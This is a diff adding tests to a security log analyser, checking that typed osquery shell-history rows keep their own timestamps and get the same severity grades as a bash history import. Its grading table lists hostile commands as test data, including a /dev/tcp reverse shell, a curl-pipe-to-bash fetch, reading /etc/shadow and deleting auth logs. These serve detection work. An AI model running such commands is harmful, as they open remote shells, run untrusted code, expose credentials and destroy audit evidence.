@@ -1,5 +1,6 @@
 import { describe, it, expect } from "vitest";
 import { parseOsqueryLog } from "../../src/analysis/osqueryImport.js";
+import { parseShellHistoryFile } from "../../src/analysis/bashHistoryImport.js";
 import { detectImportKind } from "../../src/analysis/importDetect.js";
 import { correlateEvents } from "../../src/analysis/correlate.js";
 import type { SiemEvent } from "../../src/analysis/siemImport.js";
@@ -310,6 +311,115 @@ describe("parseOsqueryLog — tables that name the column `command` (#4221)", ()
     const [e] = rows("shell_history", history(command)).events;
     expect(e.description).toMatch(/command=.{120}#[0-9a-f]{16}, uid=1000/);
     expect(e.commandLine).toBe(command);
+  });
+});
+
+// #4242: a line somebody typed keeps the time it was typed, and gets the grade a history file gives it.
+describe("parseOsqueryLog — typed shell history lines (#4242)", () => {
+  const QUERY_TIME = "2024-08-01T12:00:00.000Z";
+  const TYPED = 1700000000;
+  const TYPED_TIME = "2023-11-14T22:13:20.000Z";
+  const FILE = { history_file: "/root/.bash_history" };
+  const rows = (columns: object, over: object = {}) =>
+    parseOsqueryLog(ndjson(line({ name: "pack/example/typed", columns, ...over }))).events;
+  const typed = (over: object, more: object = {}) =>
+    rows({ uid: "1000", command: "ls -la", ...FILE, ...over }, more)[0];
+
+  it.each([
+    ["text", String(TYPED)],
+    ["a number", TYPED],
+    ["milliseconds", String(TYPED * 1000)],
+  ])("uses the row's own time given as %s", (_what, time) => {
+    expect(typed({ time }).timestamp).toBe(TYPED_TIME);
+  });
+
+  it("gives each row of a snapshot its own time", () => {
+    const snapshot = [
+      { command: "ls -la", time: String(TYPED), ...FILE },
+      { command: "cd /srv", time: String(TYPED + 60), ...FILE },
+    ];
+    const { events } = parseOsqueryLog(ndjson(line({ columns: undefined, action: "snapshot", snapshot })));
+    expect(events.map((e) => e.timestamp).sort()).toEqual([TYPED_TIME, "2023-11-14T22:14:20.000Z"]);
+  });
+
+  it.each([
+    ["zero", { time: "0" }],
+    ["empty", { time: "" }],
+    ["missing", {}],
+    ["not a number", { time: "abc" }],
+    ["later than the query", { time: "1800000000" }],
+  ])("keeps the query time when the row's time is %s", (_what, over) => {
+    expect(typed(over).timestamp).toBe(QUERY_TIME);
+  });
+
+  it("keeps the query time of a removed row, which says when the line left the file", () => {
+    expect(typed({ time: String(TYPED) }, { action: "removed" }).timestamp).toBe(QUERY_TIME);
+  });
+
+  it("counts one command typed at two times on one row, from the first to the last time", () => {
+    const at = (time: number) =>
+      line({ name: "pack/example/typed", columns: { command: "ls -la", time: String(time), ...FILE } });
+    const { events } = parseOsqueryLog(ndjson(at(TYPED + 60), at(TYPED)));
+    expect(events).toMatchObject([
+      { count: 2, timestamp: TYPED_TIME, endTimestamp: "2023-11-14T22:14:20.000Z" },
+    ]);
+  });
+
+  it.each([
+    ["cat /etc/shadow", "High"],
+    ["bash -i >& /dev/tcp/203.0.113.5/4444 0>&1", "High"],
+    ["rm -rf /var/log/auth.log", "High"],
+    ["curl http://203.0.113.5/x.sh | bash", "High"],
+    ["/tmp/.x --daemon", "Medium"],
+    ["crontab -e", "Medium"],
+    ["chmod u+s /opt/example/helper", "Medium"],
+    ["chmod +x /dev/shm/a", "Medium"],
+    ["sudo -l", "Medium"],
+    ["wget http://203.0.113.5/tool.tgz", "Low"],
+    ["ssh alex@files.example.com", "Low"],
+    ["ls -la", "Info"],
+    ["cd /srv", "Info"],
+    ["git add .", "Info"],
+    ["docker compose up -d", "Info"],
+    ["cat /tmp/notes.txt", "Info"],
+  ])("grades %s like the history file import: %s", (command, severity) => {
+    const [file] = parseShellHistoryFile(`${command}\n`).events;
+    const row = typed({ command, time: "0" });
+    expect(row.severity).toBe(severity);
+    expect(file.severity).toBe(severity);
+    expect([...(row.mitreTechniques ?? [])].sort()).toEqual([...(file.mitreTechniques ?? [])].sort());
+  });
+
+  it("knows a history row by its columns: a command with a history file or an epoch time", () => {
+    const command = "cat /etc/shadow";
+    expect(rows({ command, time: String(TYPED) })[0]).toMatchObject({
+      severity: "High",
+      timestamp: TYPED_TIME,
+    });
+    expect(rows({ command, time: "0" })[0].severity).toBe("High");
+    expect(rows({ command, ...FILE })[0].severity).toBe("High");
+    expect(rows({ command })[0].severity).toBe("Info");
+    expect(rows({ command, time: "12:30" })[0].severity).toBe("Info");
+  });
+
+  it("reads a row that also has a process command line as a process row", () => {
+    const [e] = rows({ cmdline: "ls /srv", command: "cat /etc/shadow", time: String(TYPED), ...FILE });
+    expect(e).toMatchObject({ severity: "Info", timestamp: QUERY_TIME });
+  });
+
+  it.each([
+    "cd / && run-parts --report /etc/cron.hourly",
+    "cmp -s shadow.bak /etc/shadow",
+    "rm -f /var/log/example.log.7.gz",
+  ])("leaves the system's own command Info in process, crontab and container rows: %s", (command) => {
+    const time = String(TYPED);
+    const others = [
+      { pid: "4410", path: "/bin/sh", cmdline: command, time },
+      { minute: "17", hour: "*", command, path: "/etc/crontab" },
+      { id: "0123456789ab", name: "/app1", image: "example/app:1", command, state: "running" },
+    ];
+    for (const columns of others)
+      expect(rows(columns)[0]).toMatchObject({ severity: "Info", timestamp: QUERY_TIME });
   });
 });
 
